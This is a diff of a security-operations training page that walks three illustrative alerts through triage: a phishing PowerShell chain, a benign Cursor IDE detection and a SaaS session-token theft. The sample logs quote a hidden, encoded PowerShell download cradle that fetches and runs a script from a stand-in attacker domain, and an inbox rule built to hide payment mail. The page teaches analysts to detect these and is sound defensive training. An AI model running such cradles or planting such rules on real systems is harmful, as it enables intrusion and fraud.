@@ -1,7 +1,7 @@
 ---
 title: "Alert working example"
 description: "Three alerts read through the Alert phase: a finance-team phishing event, a developer-workstation alert that looks like a benign true positive, and a SaaS-tenant token theft."
-techVerified: "2026-11-30"
+techVerified: "2026-12-01"
 ---
 
 import SubPageHero from "@/components/assured/SubPageHero.astro";
@@ -12,19 +12,19 @@ import DefineTerm from "@/components/assured/DefineTerm.astro";
 import KeyTakeaway from "@/components/assured/KeyTakeaway.astro";
 import ContinueCard from "@/components/assured/ContinueCard.astro";
 import Callout from "@/components/assured/Callout.astro";
-import Reveal from "@/components/assured/Reveal.astro";
+import CodeAnnotate from "@/components/assured/CodeAnnotate.astro";
 import "@/styles/pages/alert.css";
 
 <SubPageHero
   phase="alert"
   pillarIndex="Example"
-  lede="Three alerts read through the Alert phase. One is a real endpoint intrusion, one is a correct detection of benign developer tooling, and one is a real intrusion that never touches an endpoint at all. Alert understands each one. The verdicts come in later phases."
+  lede="Three alerts read through the Alert phase. One is a real endpoint intrusion, one is a correct detection of benign developer tooling, and one is a real intrusion that never touches an endpoint at all. Each is read from the data points it carries, and each ends with a short note on what fired and why."
 />
 
 <PillNav chapter="alert" />
 
 <Callout variant="info" title="Three examples threaded through every chapter">
-These three examples run through every later chapter. The finance-team phishing example (Example A: real intrusion, endpoint-origin) escalates to <DefineTerm term="Incident Response" display="incident response" /> in a later phase. The Cursor IDE Empire-pattern example (Example B) is a <DefineTerm term="Benign True Positive" display="benign true positive" />: the rule fired on exactly the behavior it describes, which turned out to be the IDE's extension host doing its documented job. That verdict is reached after Alert, and the example ends in a <DefineTerm term="Documented Close" display="documented close" /> at Escalation. The SaaS <DefineTerm term="Token Theft" display="token-theft" /> example (Example C: real intrusion, identity-origin, no endpoint evidence at all) shows that Alert works the same way when there is no host. The [worked examples](/docs/examples/) summarize all three on one page, with a fourth, [Example D](/docs/examples/example-d/), on a burst that never happened.
+These three examples run through every later chapter. The finance-team phishing example (Example A: real intrusion, endpoint-origin) escalates to <DefineTerm term="Incident Response" display="incident response" /> in a later phase. The Cursor IDE Empire-pattern example (Example B) is a <DefineTerm term="Benign True Positive" display="benign true positive" />: the rule fired on exactly the behavior it describes, which turned out to be the IDE's extension host doing its documented job, and the example ends in a <DefineTerm term="Documented Close" display="documented close" /> at Escalation. The SaaS <DefineTerm term="Token Theft" display="token-theft" /> example (Example C: real intrusion, identity-origin, no endpoint evidence at all) shows that Alert works the same way when there is no host. The [worked examples](/docs/examples/) summarize all three on one page, with a fourth, [Example D](/docs/examples/example-d/), on a burst that never happened.
 </Callout>
 
 <Callout variant="warn" title="The examples are illustrative, not photorealistic">
@@ -50,50 +50,53 @@ The spine of the whole walkthrough: a phishing-delivered process chain on a fina
       <li><code>-EncodedCommand</code> with <code>-NoProfile</code>, a near-universal indicator of automated execution.</li>
       <li>An outbound connection to a low-reputation domain within 30 seconds, read from the web proxy logs.</li>
     </ul>
-    <p>It is a correlation rule built on behavior rather than a signature for one file. Its metadata documents roughly 1 fire in 200 as a <DefineTerm term="False Positive" display="false positive" /> (a precision of about 99.5%), and precision is highest when the chain is complete. Three signals in one chain make this a rule that is rarely wrong, so the alert is unlikely to be a false positive before the payload is even open.</p>
-    <p>A currency note: the parent is the Windows shell, not Word. Since Microsoft began blocking macros in internet-sourced Office files by default in 2022, much commodity initial access has moved to LNK and <DefineTerm term="HTML Smuggling" display="HTML smuggling" />, fake-update lures, and paste-and-run lures (<DefineTerm term="ClickFix (fake CAPTCHA / paste-and-run)" display="ClickFix" />, ATT&amp;CK T1204.004, User Execution: Malicious Copy and Paste). A paste-and-run lure delivers no file, so the <DefineTerm term="Mark of the Web (MOTW)" display="Mark of the Web" /> and Office's macro block never come into play: the user runs the command, and the only process between the user and <DefineTerm term="PowerShell" /> is Explorer, which owns the Run dialog. That is why the rule's first leg names explorer.exe as well as Office.</p>
+    <p>It is a correlation rule built on behavior rather than a signature for one file. Its metadata documents roughly 1 fire in 200 as a <DefineTerm term="False Positive" display="false positive" /> (a precision of about 99.5%), and precision is highest when the chain is complete. Three signals in one chain make this a rule that is rarely wrong, so the alert is unlikely to be a false positive even before you read the data points.</p>
+    <p>One note on current tradecraft: the parent is the Windows shell, not Word. Since Microsoft began blocking macros in internet-sourced Office files by default in 2022, much commodity initial access has moved to LNK and <DefineTerm term="HTML Smuggling" display="HTML smuggling" />, fake-update lures, and paste-and-run lures (<DefineTerm term="ClickFix (fake CAPTCHA / paste-and-run)" display="ClickFix" />, ATT&amp;CK T1204.004, User Execution: Malicious Copy and Paste). A paste-and-run lure delivers no file, so the <DefineTerm term="Mark of the Web (MOTW)" display="Mark of the Web" /> and Office's macro block never come into play: the user runs the command, and the only process between the user and <DefineTerm term="PowerShell" /> is Explorer, which owns the Run dialog. That is why the rule's first leg names explorer.exe as well as Office.</p>
   </div>
 
   <div data-step class="example-step">
     <h3>Step 2. Understand the data points</h3>
-    <p>The alert carries two records, the process event and the proxy connection. Each field has a meaning the analyst has to know:</p>
-    <Reveal summary="Show the raw records behind the summary" variant="example">
-    <pre><code>{`EDR process event, laptop-finance-09, 2026-03-03 09:11:41 UTC
-  process:  powershell.exe          pid: 8128   user: dlin
-  parent:   explorer.exe            pid: 4416   (dlin's desktop shell)
-  cmdline:  powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3...
-  decoded:  IEX (New-Object Net.WebClient).DownloadString('https://invoice-records[.]example/upd')
-
-Web proxy, 09:11:43 UTC
-  laptop-finance-09  dlin  CONNECT invoice-records[.]example:443  203.0.113.77
-  bytes_in=18432`}</code></pre>
-    <p>The summary below rests on three fields: the parent, the command line, and the destination.</p>
-    </Reveal>
-    <ul class="example-step__list">
-      <li><strong>Command line.</strong> <code>powershell.exe -NoP -W Hidden -EncodedCommand &lt;base64&gt;</code>. <code>-NoP</code> skips profile scripts, <code>-W Hidden</code> hides the window, and the base64 is a command in encoded form, not encrypted. A decoding tool turns it into a one-line download cradle that pulls a script from <code>invoice-records[.]example/upd</code> and runs it in memory.</li>
-      <li><strong>Parent process.</strong> explorer.exe (PID 4416) → powershell.exe (PID 8128). Explorer is the parent because the Run dialog belongs to it. The alert shows the parent. Rebuilding the rest of the tree is investigation work for <a href="/docs/uncover/">Uncover</a>.</li>
-      <li><strong>Network.</strong> 09:11:43 UTC: through the web proxy, a connection to <code>invoice-records[.]example:443</code> (203.0.113.77), 18,432 bytes in. The proxy shows a completed transfer. It does not show what the host did with it.</li>
-      <li><strong>Intelligence on the indicator.</strong> The destination domain was registered four days ago (2026-02-27) and carries a free domain-validated <DefineTerm term="Transport Layer Security (TLS)" display="TLS" /> certificate issued the same day, visible in Certificate Transparency logs. It has low prevalence and resolves to a hosting provider that appears repeatedly in commodity-phishing reporting.</li>
-    </ul>
-    <p class="example-step__what-not"><strong>What a less experienced analyst could miss:</strong> treating the decoded command as proof that it ran. Decoding shows what the command would do. Whether it ran, and what it did, is for Uncover.</p>
+    <p>The alert carries two records, the process event and the proxy connection.</p>
+    <CodeAnnotate
+      title="Example A: the alert's two records"
+      code={[
+    `EDR process event, laptop-finance-09, 2026-03-03 09:11:41 UTC`,
+    `  process:  powershell.exe          pid: 8128   user: dlin`,
+    `  parent:   explorer.exe            pid: 4416   (dlin's desktop shell)`,
+    `  cmdline:  powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3...`,
+    `  decoded:  IEX (New-Object Net.WebClient).DownloadString('https://invoice-records[.]example/upd')`,
+    ``,
+    `Web proxy, 09:11:43 UTC`,
+    `  laptop-finance-09  dlin  CONNECT invoice-records[.]example:443  203.0.113.77`,
+    `  bytes_in=18432`,
+  ].join("\n")}
+      notes={[
+        { find: "explorer.exe", label: "Parent process", note: "Explorer is the parent because the Run dialog belongs to it, which is the edge a pasted command leaves. The alert shows this one parent and no further ancestry." },
+        { find: "-NoP -W Hidden", label: "Flags", note: "-NoP skips profile scripts and -W Hidden hides the window, so the command runs with nothing visible to the user." },
+        { find: "-EncodedCommand", label: "Encoded command", note: "The base64 text is a command in encoded form, not encrypted, so it decodes locally with no key." },
+        { find: "decoded:", label: "Decoded command", note: "A decoding tool turns the blob into a one-line download cradle that pulls a script from invoice-records[.]example and runs it in memory. Decoding shows what the command would do, not whether it ran." },
+        { find: "CONNECT", label: "Destination", note: "Two seconds after PowerShell started, the proxy logged a connection to the same domain the decoded command names. That match ties the process to the network call." },
+        { find: "bytes_in=18432", label: "Bytes in", note: "18,432 bytes came back, so the proxy shows a completed transfer. It does not show what the host did with the data." },
+      ]}
+    />
+    <p>The enrichment on the destination adds that the domain was registered four days ago (2026-02-27) and carries a free domain-validated <DefineTerm term="Transport Layer Security (TLS)" display="TLS" /> certificate issued the same day, visible in Certificate Transparency logs. It has low prevalence and resolves to a hosting provider that appears repeatedly in commodity-phishing reporting.</p>
+    <p class="example-step__what-not"><strong>What a less experienced analyst could miss:</strong> treating the decoded command as proof that it ran. Decoding shows what the command would do, not whether it ran.</p>
   </div>
 
   <div data-step class="example-step">
     <h3>Step 3. Move on to Subject</h3>
-    <p>The alert is not expected activity, and Alert does not escalate, so it moves on. The note worth writing down is short:</p>
+    <p>Nothing in the alert or the company's records explains this activity as expected, so it moves on to Subject. The note worth writing down is short:</p>
     <ul class="example-step__list">
       <li><strong>Named entities from the alert:</strong> dlin (user), laptop-finance-09 (host), invoice-records[.]example and 203.0.113.77 (external infrastructure).</li>
       <li><strong>What fired and why:</strong> the correlation rule matched a Windows-shell-to-PowerShell chain with an encoded command and a connection to a new domain.</li>
       <li><strong>Decoded:</strong> the download cradle above.</li>
     </ul>
-    <p>Subject asks who dlin is and what this account normally does.</p>
+    <p class="intro-after-list">Subject asks who dlin is and what this account normally does.</p>
   </div>
 
 </ExampleStepper>
 
 </ChapterExample>
-
----
 
 <h2 id="example-b">Example B: The developer-workstation Empire-pattern alert</h2>
 
@@ -108,49 +111,53 @@ A second alert fires eight days after Example A, on Wednesday 11 March, on a dif
 
   <div data-step class="example-step">
     <h3>Step 1. Read the detection</h3>
-    <p>The rule is a cross-platform rule, hand-written logic describing a behavior sequence (rule-based and behavioral), looking for "a helper process running without its sandbox spawns a child that opens an encrypted outbound socket." It was first written after an engagement against EmPyre, the Python macOS/Linux agent folded into Empire 2.0 in 2017, and later generalized. The lineage is a calibration fact: EmPyre needed Python 2.7, which Apple removed in macOS 12.3 (2022). Current Python- and Node-based macOS implants still match the generalized behavior, but developer tooling produces it far more often: on macOS developer hosts the rule fires about six times as often as on managed productivity laptops, mostly on <DefineTerm term="Benign True Positive" display="benign true positives" />, as the rule's metadata records. That history lowers the starting estimate of how likely this alert is real, before you look at any details. Lower is not zero, and the realistic threat on a developer host now rides inside the signed IDE rather than imitating it: a malicious extension (in July 2025 a fake extension from the Open VSX registry ran in Cursor and preceded the theft of about $500,000 in cryptocurrency, <a href="https://securelist.com/open-source-package-for-cursor-ai-turned-into-a-crypto-heist/116908/">Kaspersky</a>), a rogue <DefineTerm term="Model Context Protocol (MCP)" display="MCP" /> server, a poisoned package script, or a coding agent steered by instructions hidden in a file or page it reads (<DefineTerm term="Indirect Prompt Injection" display="indirect prompt injection" />).</p>
+    <p>The rule is hand-written logic that describes a behavior sequence, so it is both rule-based and behavioral, and it runs on every platform. It looks for "a helper process running without its sandbox spawns a child that opens an encrypted outbound socket." It was first written after an engagement against EmPyre, the Python macOS/Linux agent folded into Empire 2.0 in 2017, and later generalized. The lineage is a calibration fact: EmPyre needed Python 2.7, which Apple removed in macOS 12.3 (2022). Current Python- and Node-based macOS implants still match the generalized behavior, but developer tooling produces it far more often: on macOS developer hosts the rule fires about six times as often as on managed productivity laptops, mostly on <DefineTerm term="Benign True Positive" display="benign true positives" />, as the rule's metadata records.</p>
+    <p>That history lowers the starting estimate of how likely this alert is real, before you look at any details. Lower is not zero, and the realistic threat on a developer host now rides inside the signed IDE rather than imitating it: a malicious extension (in July 2025 a fake extension from the Open VSX registry ran in Cursor and preceded the theft of about $500,000 in cryptocurrency, <a href="https://securelist.com/open-source-package-for-cursor-ai-turned-into-a-crypto-heist/116908/">Kaspersky</a>), a rogue <DefineTerm term="Model Context Protocol (MCP)" display="MCP" /> server, a poisoned package script, or a coding agent steered by instructions hidden in a file or page it reads (<DefineTerm term="Indirect Prompt Injection" display="indirect prompt injection" />).</p>
   </div>
 
   <div data-step class="example-step">
     <h3>Step 2. Understand the data points</h3>
-    <Reveal summary="Show the raw records behind the summary" variant="example">
-    <pre><code>{`EDR process event, dev-mac-0417, 2026-03-11 14:03:10 UTC
-  process:  Cursor Helper (Plugin)   pid: 41877   user: user-7f3a (pseudonymized)
-  parent:   Cursor Helper (Plugin) --type=utility   (the extension host, no sandbox)
-  image:    /Applications/Cursor.app/Contents/Frameworks/Cursor Helper (Plugin).app/Contents/MacOS/Cursor Helper (Plugin)
-  script:   /Applications/Cursor.app/Contents/Resources/app/extensions/...
-  signing:  Developer ID Application: Anysphere (Team ID verified), notarized by Apple
-
-EDR network events, 14:03:11 UTC
-  pid 41877 -> repo42.cursor.sh:443   TLS, certificate valid for the requested name
-  pid 41877 -> api2.cursor.sh:443     TLS, certificate valid for the requested name`}</code></pre>
-    <p>The summary below rests on the script path inside the signed bundle and the destination names. The record does not say which extension the script belongs to.</p>
-    </Reveal>
-    <ul class="example-step__list">
-      <li><strong>Command line.</strong> The parent is the extension host, <code>Cursor Helper (Plugin) --type=utility</code>, vendor-standard. The child (PID 41877) is the same binary running a script from <code>/Applications/Cursor.app/Contents/Resources/app/extensions/</code>, the built-in extensions directory inside the app bundle. In VS Code-family editors such as Cursor, the extension host legitimately launches processes of its own.</li>
-      <li><strong>Signing.</strong> The binary is signed with Anysphere's Developer ID and <DefineTerm term="Notarization" display="notarized by Apple">Apple's automated malware scan of software signed with a Developer ID. A notarization ticket shows Apple scanned that exact build; it does not show that the build's behavior on your host is benign.</DefineTerm>. The signature covers the bundle, not which extension or agent action told the host to launch the child.</li>
-      <li><strong>Network.</strong> <DefineTerm term="Transport Layer Security (TLS)" display="TLS" /> connections only to Cursor-owned domains on the vendor's published network allowlist (<code>&#42;.cursor.sh</code>, <code>&#42;.cursorapi.com</code>), all with valid certificates matching the requested names. Cursor routes model requests through its own backend, so no direct connection to a model provider is expected.</li>
-      <li><strong>Intelligence on the indicator.</strong> Nothing in current intelligence ties the vendor, the binary's hash, or the destinations to malicious activity.</li>
-    </ul>
+    <p>The alert carries the process event and two network events.</p>
+    <CodeAnnotate
+      title="Example B: the alert's records"
+      code={[
+    `EDR process event, dev-mac-0417, 2026-03-11 14:03:10 UTC`,
+    `  process:  Cursor Helper (Plugin)   pid: 41877   user: user-7f3a (pseudonymized)`,
+    `  parent:   Cursor Helper (Plugin) --type=utility   (the extension host, no sandbox)`,
+    `  image:    /Applications/Cursor.app/Contents/Frameworks/Cursor Helper (Plugin).app/Contents/MacOS/Cursor Helper (Plugin)`,
+    `  script:   /Applications/Cursor.app/Contents/Resources/app/extensions/...`,
+    `  signing:  Developer ID Application: Anysphere (Team ID verified), notarized by Apple`,
+    ``,
+    `EDR network events, 14:03:11 UTC`,
+    `  pid 41877 -> repo42.cursor.sh:443   TLS, certificate valid for the requested name`,
+    `  pid 41877 -> api2.cursor.sh:443     TLS, certificate valid for the requested name`,
+  ].join("\n")}
+      notes={[
+        { find: "--type=utility", label: "Parent process", note: "The parent is the extension host, which is vendor-standard. In VS Code-family editors such as Cursor, the extension host legitimately launches processes of its own." },
+        { find: "script:", label: "Child script path", note: "The child is the same binary running a script from the built-in extensions directory inside the app bundle. The record does not say which extension the script belongs to, which is the open question." },
+        { find: "signing:", label: "Signing", note: "Anysphere's Developer ID and Apple's notarization show who published the binary and that Apple scanned that exact build. They do not show which extension or agent action told the host to launch the child." },
+        { find: "repo42.cursor.sh:443", label: "First destination", note: "A TLS connection to a Cursor-owned domain on the vendor's published network allowlist (*.cursor.sh and *.cursorapi.com), with a certificate matching the requested name." },
+        { find: "api2.cursor.sh:443", label: "Second destination", note: "Also on the allowlist. Cursor routes model requests through its own backend, so no direct connection to a model provider is expected." },
+      ]}
+    />
+    <p>Nothing in current intelligence ties the vendor, the binary's hash, or the destinations to malicious activity.</p>
     <p class="example-step__what-not"><strong>What a less experienced analyst could miss:</strong> treating "signed and notarized" as a clear on its own. Signed malware exists, and so do stolen certificates; the signature proves who published the binary, not that its behavior is benign. It also does not cover the extension code the signed host runs.</p>
   </div>
 
   <div data-step class="example-step">
     <h3>Step 3. Move on to Subject</h3>
-    <p>The rule fired on exactly the behavior it describes, and the data points all point to the IDE's extension host doing its documented job. The alert still cannot show that the activity is a <DefineTerm term="Benign True Positive" display="benign true positive" />, because that needs knowing what code the extension host was running. That verdict comes after Alert, so the alert moves on. The note worth writing down:</p>
+    <p>The rule fired on exactly the behavior it describes, and the data points all point to the IDE's extension host doing its documented job. What the alert leaves open is which code the extension host was running, and the <DefineTerm term="Benign True Positive" display="benign true positive" /> call rests on that answer, so the alert moves on to Subject. The note worth writing down:</p>
     <ul class="example-step__list">
       <li><strong>Named entities from the alert:</strong> the user (pseudonymized), dev-mac-0417 (host), Cursor Helper (Plugin) and its child process (binary), Cursor's vendor endpoints (external).</li>
       <li><strong>What fired and why:</strong> a helper process without its sandbox spawned a child that opened encrypted outbound connections, which matches the rule's generalized Empire-style behavior. The rule fires about six times as often on developer hosts, mostly on benign activity.</li>
       <li><strong>Looked up:</strong> the rule's documented history, and that the destinations are on the vendor's published allowlist.</li>
     </ul>
-    <p>Subject asks who this user is and what their role normally does on this host.</p>
+    <p class="intro-after-list">Subject asks who this user is and what their role normally does on this host.</p>
   </div>
 
 </ExampleStepper>
 
 </ChapterExample>
-
----
 
 <h2 id="example-c">Example C: The SaaS-tenant token-theft alert</h2>
 
@@ -176,34 +183,44 @@ The third example never touches an endpoint. Everything the analyst will see liv
 
   <div data-step class="example-step">
     <h3>Step 2. Understand the data points</h3>
-    <p>The alert carries the <DefineTerm term="Identity Provider (IdP)" display="identity provider" />'s risk event and the tenant audit record:</p>
-    <Reveal summary="Show the raw records behind the summary" variant="example">
-    <pre><code>{`IdP risk event, user rvega, 2026-03-12
-  09:03:12 UTC  session reuse   ip: 198.51.100.77 (AS64502)   user_agent: new   device: unregistered
-                mfa: none        session: S2   risk: flagged (policy in report-only mode)
-
-Tenant audit log
-  09:06:55 UTC  New-InboxRule  user: rvega  session: S2  client_ip: 198.51.100.77
-                name: "."  subject_or_body_contains: invoice, payment, bank
-                move_to_folder: RSS Subscriptions  mark_as_read: true`}</code></pre>
-    <p>The session field is the join: S2 appears in both records. That single field makes this one story instead of two unrelated events.</p>
-    </Reveal>
-    <ul class="example-step__list">
-      <li><strong>Session reuse.</strong> At 09:03:12 UTC, session S2 was presented from 198.51.100.77 (a VPS on AS64502, another country) with a new fingerprint and no <DefineTerm term="Multi-Factor Authentication (MFA)" display="MFA" /> event. A legitimate sign-in from a new device needs a fresh authentication ceremony, so token reuse without one is the signature of <DefineTerm term="Session Hijack" display="session hijack" /> via a stolen cookie.</li>
-      <li><strong>Inbox rule.</strong> At 09:06:55 UTC, a new rule named <code>.</code> (a single dot) moved messages containing "invoice", "payment", or "bank" to the RSS Subscriptions folder and marked them as read. The audit record carries session S2 and the same VPS IP.</li>
-      <li><strong>Intelligence on the indicator.</strong> The source IP belongs to a hosting provider whose range appears in current reporting on <DefineTerm term="AiTM Phishing" display="AiTM phishing kits" />, which proxy the real login page, relay the password and the MFA approval as the user types them, and capture the session cookie the real service issues.</li>
-    </ul>
+    <p>The alert carries the <DefineTerm term="Identity Provider (IdP)" display="identity provider" />'s risk event and the tenant audit record.</p>
+    <CodeAnnotate
+      title="Example C: the alert's two records"
+      code={[
+    `IdP risk event, user rvega, 2026-03-12`,
+    `  09:03:12 UTC  session reuse   ip: 198.51.100.77 (AS64502)   user_agent: new   device: unregistered`,
+    `                mfa: none        session: S2   risk: flagged (policy in report-only mode)`,
+    ``,
+    `Tenant audit log`,
+    `  09:06:55 UTC  New-InboxRule  user: rvega  session: S2  client_ip: 198.51.100.77`,
+    `                name: "."  subject_or_body_contains: invoice, payment, bank`,
+    `                move_to_folder: RSS Subscriptions  mark_as_read: true`,
+  ].join("\n")}
+      notes={[
+        { find: "session reuse", label: "Session reuse", note: "Session S2 was presented from a VPS on AS64502 in another country. A legitimate sign-in from a new device needs a fresh authentication ceremony, so reuse without one is the signature of session hijack via a stolen cookie." },
+        { find: "user_agent: new   device: unregistered", label: "Fingerprint", note: "The user agent and device details do not match anything this account has used, which fits a different person holding the token." },
+        { find: "mfa: none", label: "No MFA event", note: "No multi-factor event sits behind this session, so nothing authenticated the person who presented it." },
+        { find: "risk: flagged", label: "Risk flag", note: "The identity provider flagged the session but its policy was in report-only mode, so it logged the risk without blocking anything." },
+        { find: "session: S2", nth: 1, label: "Session in the risk event", note: "The session field is the join. S2 appears in both records, and that single field makes this one story instead of two unrelated events." },
+        { find: "session: S2", nth: 2, label: "Session in the audit record", note: "The same session S2 created the inbox rule, from the same VPS address, so one actor performed both actions." },
+        { find: "name: \".\"", label: "Rule name", note: "A rule named with a single dot is built to be overlooked in the mailbox rule list." },
+        { find: "subject_or_body_contains", label: "Match terms", note: "The rule matches payment-themed mail, the kind an attacker wants to see first and the account owner not to." },
+        { find: "move_to_folder", label: "Destination folder", note: "Matching messages move to a folder people rarely open, so the owner does not see them arrive." },
+        { find: "mark_as_read", label: "Marked as read", note: "Marking the messages as read removes the unread count that would otherwise draw the owner's eye." },
+      ]}
+    />
+    <p>The source IP belongs to a hosting provider whose range appears in current reporting on <DefineTerm term="AiTM Phishing" display="AiTM phishing kits" />, which proxy the real login page, relay the password and the <DefineTerm term="Multi-Factor Authentication (MFA)" display="MFA" /> approval as the user types them, and capture the session cookie the real service issues.</p>
     <p class="example-step__what-not"><strong>What a less experienced analyst could miss:</strong> the session field. Read as separate events, a session from a new network and a mail rule look like a <DefineTerm term="Virtual Private Network (VPN)" display="VPN" /> and some tidying. Read by session, they are one actor acting in the account twice, with the second action hiding mail.</p>
   </div>
 
   <div data-step class="example-step">
     <h3>Step 3. Move on to Subject</h3>
-    <p>Alert never escalates, even when the signals are strong. Example C moves on to Subject with those signals noted: a session reused with no authentication behind it, and an <DefineTerm term="Inbox Rule" display="inbox rule" /> that hides payment-themed mail, from that same session. The note worth writing down:</p>
+    <p>Example C moves on to Subject with strong signals noted: a session reused with no authentication behind it, and an <DefineTerm term="Inbox Rule" display="inbox rule" /> that hides payment-themed mail, created from that same session. The note worth writing down:</p>
     <ul class="example-step__list">
       <li><strong>Named entities from the alert:</strong> rvega (user), session S2, the IP 198.51.100.77, and the inbox rule named <code>.</code>.</li>
       <li><strong>What fired and why:</strong> the correlation of an <DefineTerm term="Identity Provider (IdP)" display="IdP" /> risk event and a new inbox rule on one account and session, within 30 minutes.</li>
     </ul>
-    <p>Subject asks who rvega is and what this account normally does.</p>
+    <p class="intro-after-list">Subject asks who rvega is and what this account normally does.</p>
   </div>
 
 </ExampleStepper>
@@ -212,7 +229,7 @@ Tenant audit log
 
 <h2 id="side-by-side">Three examples side by side</h2>
 
-The same reading produced all three notes, and none became a verdict at Alert. In Example A and Example C the alert moves on with strong signals noted. In Example B the data points favor benign activity, but the <DefineTerm term="Benign True Positive" display="benign true positive" /> call is made in a later phase.
+The same reading produced all three notes. In Example A and Example C the alert moves on with strong signals noted. In Example B the data points favor benign activity, but the <DefineTerm term="Benign True Positive" display="benign true positive" /> call rests on facts the alert does not carry, so it moves on too.
 
 | | Example A | Example B | Example C |
 |---|---|---|---|
@@ -220,10 +237,10 @@ The same reading produced all three notes, and none became a verdict at Alert. I
 | Data points read | Parent process, encoded command line, destination and bytes in | Child script path inside the bundle, signing status, destination names | S2 in the risk event and the audit record, the new fingerprint, the inbox rule |
 | Intelligence on the indicator | Domain registered four days ago, same-day certificate | Vendor and destinations match the published allowlist | Source IP in a range seen in <DefineTerm term="Adversary-in-the-Middle (AiTM)" display="AiTM" /> reporting |
 | What fired and why | Shell-to-PowerShell chain, encoded command, new domain | Unsandboxed helper spawned a child with encrypted outbound connections | Replayed session followed by a new inbox rule |
-| Where Alert ended | On to Subject | On to Subject; the benign call comes later | On to Subject, strong signals noted |
+| Where Alert ended | On to Subject | On to Subject, with data points favoring benign | On to Subject, strong signals noted |
 
 <KeyTakeaway>
-Alert reads the rule and the data points the alert carries, and writes down what fired and why. It does not declare incidents, run queries, or hand anything off. Example C makes the parsing chapter's point: with no process tree, the identity chain is the spine of the alert. All three examples continue on every later example page.
+Alert reads the rule and the data points the alert carries, and writes down what fired and why. Example C makes the parsing chapter's point: with no process tree, the identity chain is the spine of the alert. All three examples continue on every later example page.
 </KeyTakeaway>
 
 <ContinueCard
